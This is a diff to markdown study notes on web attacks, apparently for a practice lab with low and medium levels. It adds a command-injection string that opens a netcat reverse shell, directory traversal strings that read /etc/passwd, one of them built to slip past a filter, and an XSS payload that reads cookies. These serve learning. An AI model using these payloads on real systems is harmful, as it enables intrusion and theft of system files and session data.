@@ -51,7 +51,14 @@ IDOR stands for Insecure Direct Object Reference and is a type of access control
 1. Sometimes, filters block specific keywords like /etc/passwd. You can bypass this with Current Directory Trick: Adding /.. or /. to confuse the filter or `....//....//....//etc/passwd`
 1. Try it from url if the website block or filter, and error message is the friend to exploit this.
 1. Remote File Inclusion - RFI 
-
-
-
 ![image](https://github.com/user-attachments/assets/4cd200e5-c097-4c0f-8801-c45e0cd395b5)
+
+
+## Common Injections:
+* Inject the shell script in search :- 127.0.0.1 && nc -e /bin/sh 127.0.0.1 8888
+* Setup the NC listing : nc -lvnp 8888
+## File Inclusion:
+* Low place this on the URL : ..././..././.././.././.././.././etc/passwd
+* medium place in url = : file:///etc/passwd
+## XXS DOM
+* XSS DOM <script>alert(document.cookie)</script>
